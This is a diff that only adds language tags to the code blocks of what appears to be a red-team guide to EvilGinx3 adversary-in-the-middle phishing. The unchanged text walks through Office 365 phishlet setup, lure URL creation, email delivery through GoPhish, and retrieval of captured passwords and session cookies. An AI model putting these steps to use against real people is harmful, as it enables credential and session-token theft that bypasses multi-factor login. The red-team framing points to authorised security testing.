@@ -138,7 +138,7 @@ the primary tool for red teams demonstrating the risk of adversary-in-the-middle
 
 4. Configure the domain and IP in EvilGinx3:
 
-   ```
+   ```text
    config domain example-phish.com
    config ipv4 <server-ip>
    ```
@@ -151,27 +151,27 @@ the primary tool for red teams demonstrating the risk of adversary-in-the-middle
 1. Select or create a phishlet for the target service (e.g., Microsoft 365,
    Google Workspace):
 
-   ```
+   ```text
    phishlets hostname o365 login.example-phish.com
    phishlets enable o365
    ```
 
 2. Verify phishlet is active and SSL certificate is issued:
 
-   ```
+   ```text
    phishlets
    ```
 
 3. Create a lure URL for the phishing campaign:
 
-   ```
+   ```text
    lures create o365
    lures get-url 0
    ```
 
 4. Optionally configure a redirect URL for post-capture:
 
-   ```
+   ```text
    lures edit 0 redirect_url https://legitimate-site.com
    ```
 
@@ -180,7 +180,7 @@ the primary tool for red teams demonstrating the risk of adversary-in-the-middle
 1. Craft a pretext email with the lure URL embedded
 2. Use GoPhish or manual SMTP for email delivery:
 
-   ```
+   ```text
    # Integration with EvilGoPhish for combined campaigns
    # Provides GoPhish email tracking + EvilGinx3 credential capture
    ```
@@ -192,14 +192,14 @@ the primary tool for red teams demonstrating the risk of adversary-in-the-middle
 
 1. Monitor EvilGinx3 for captured sessions:
 
-   ```
+   ```text
    sessions
    sessions <session-id>
    ```
 
 2. Extract captured session cookies from the session:
 
-   ```
+   ```text
    # Session output includes:
    # - Username and password
    # - Session cookies (authentication tokens)
